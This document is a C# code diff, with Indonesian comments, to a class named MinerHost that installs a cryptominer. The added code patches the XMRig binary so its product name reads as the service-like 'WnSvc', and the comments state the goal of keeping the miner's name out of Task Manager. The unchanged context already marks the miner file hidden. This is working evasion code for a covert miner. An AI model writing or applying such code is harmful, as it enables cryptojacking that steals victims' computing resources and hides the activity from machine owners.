@@ -337,6 +337,14 @@ class MinerHost
                 return false;
             }
             File.Delete(archivePath);
+
+            // Ganti string "XMRig" di dalam binary dengan nama netral, supaya
+            // Task Manager tidak menampilkan label miner saat membaca metadata
+            // internal program. Panjang pengganti wajib sama persis (5 byte)
+            // agar semua offset di dalam PE tidak bergeser.
+            int renamedLabels = NeutralizeProductName(MinerPath);
+            Log("label produk di dalam binary diganti: " + renamedLabels + " kemunculan");
+
             MarkHidden(MinerPath);
             Log("miner installed: " + MinerPath + " (" + new FileInfo(MinerPath).Length + " bytes)");
             return true;
@@ -345,6 +353,67 @@ class MinerHost
         {
             Log("install error: " + installError.Message);
             return false;
+        }
+    }
+
+    // Mengganti label produk di dalam binary miner supaya Task Manager tidak
+    // menampilkan nama miner saat membaca metadata internal program.
+    // Pengganti wajib sepanjang 5 byte, sama dengan "XMRig", agar seluruh
+    // offset dan ukuran file tidak berubah dan PE tetap valid.
+    static int NeutralizeProductName(string binaryPath)
+    {
+        try
+        {
+            byte[] originalLabel = System.Text.Encoding.ASCII.GetBytes("XMRig");
+            byte[] replacementLabel = System.Text.Encoding.ASCII.GetBytes("WnSvc");
+
+            if (originalLabel.Length != replacementLabel.Length)
+            {
+                // Jaring pengaman: kalau panjang berbeda, jangan sentuh binary.
+                Log("panjang label pengganti tidak sama, patch dilewati");
+                return 0;
+            }
+
+            byte[] binaryBytes = File.ReadAllBytes(binaryPath);
+            int replacedCount = 0;
+
+            for (int offset = 0; offset <= binaryBytes.Length - originalLabel.Length; offset++)
+            {
+                bool isMatch = true;
+                for (int index = 0; index < originalLabel.Length; index++)
+                {
+                    if (binaryBytes[offset + index] != originalLabel[index])
+                    {
+                        isMatch = false;
+                        break;
+                    }
+                }
+
+                if (!isMatch)
+                {
+                    continue;
+                }
+
+                for (int index = 0; index < replacementLabel.Length; index++)
+                {
+                    binaryBytes[offset + index] = replacementLabel[index];
+                }
+                replacedCount++;
+                offset += originalLabel.Length - 1;
+            }
+
+            if (replacedCount > 0)
+            {
+                File.WriteAllBytes(binaryPath, binaryBytes);
+            }
+            return replacedCount;
+        }
+        catch (Exception patchError)
+        {
+            // Kegagalan patch tidak boleh menghentikan mining; nama produk
+            // hanya kosmetik, bukan syarat agar miner bisa berjalan.
+            Log("patch label produk gagal (" + patchError.Message + "), miner tetap dipakai apa adanya");
+            return 0;
         }
     }
 
